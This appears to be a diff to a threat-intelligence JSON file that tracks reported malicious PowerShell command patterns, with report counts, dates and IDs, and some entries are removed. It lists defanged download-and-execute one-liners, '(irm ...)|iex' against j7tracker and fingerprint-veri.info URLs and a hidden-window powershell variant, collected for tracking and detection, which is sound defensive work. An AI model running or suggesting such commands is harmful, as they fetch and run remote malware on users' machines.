@@ -162,13 +162,11 @@
   },
   {
     "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 37,
-    "ReportCount": 37,
-    "FirstSeen": "2026-11-26T20:15:31.345000+00:00",
+    "DistinctPayloadCount": 35,
+    "ReportCount": 35,
+    "FirstSeen": "2026-11-27T02:16:57.951000+00:00",
     "LastSeen": "2026-11-29T17:38:57.424000+00:00",
     "ReportIds": [
-      "cmwxzs7ov0fty0omll0s1pyq1",
-      "cmwy06ewh0g780omlgqj6ta51",
       "cmwycp15s0gqa0omljaybbqdc",
       "cmwydhp3r0ha90oml1nct0d5i",
       "cmwydtqb80hum0oml7etj4oca",
@@ -240,9 +238,7 @@
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/6a000d322fd3c724')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/d8c3e94f491383b9')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/Girya/210e4824f07bc460')|iex",
-      "(irm 'https://j7tracker[.]gb[.]net/sw1la1x22k/c06143360118595d')|iex",
-      "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/b7b870665eb09f18')|iex",
-      "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/f4067b9e6f78715e')|iex"
+      "(irm 'https://j7tracker[.]gb[.]net/sw1la1x22k/c06143360118595d')|iex"
     ]
   },
   {
@@ -324,11 +320,10 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 8,
-    "ReportCount": 230,
-    "FirstSeen": "2026-11-26T20:14:30.408000+00:00",
+    "ReportCount": 229,
+    "FirstSeen": "2026-11-27T02:43:03.507000+00:00",
     "LastSeen": "2026-12-03T09:25:15.183000+00:00",
     "ReportIds": [
-      "cmwxzqwn00fsp0omlt2fpw17t",
       "cmwydml610hi40oml2u7u3v4n",
       "cmwydmynx0hj60omlvef1h679",
       "cmwydnli80hkh0oml9je3ct2q",
@@ -737,11 +732,10 @@
   {
     "Pattern": "powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 4,
-    "FirstSeen": "2026-11-26T20:19:33.103000+00:00",
+    "ReportCount": 3,
+    "FirstSeen": "2026-11-29T17:22:46.474000+00:00",
     "LastSeen": "2026-12-01T07:01:55.040000+00:00",
     "ReportIds": [
-      "cmwxzxe6v0fw30omliqif8ni7",
       "cmx23xm3o037u0oml286cojos",
       "cmx3rzqcx07ye0omlhr73l324",
       "cmx4cmw0z0g5h0oml1lsv1muw"
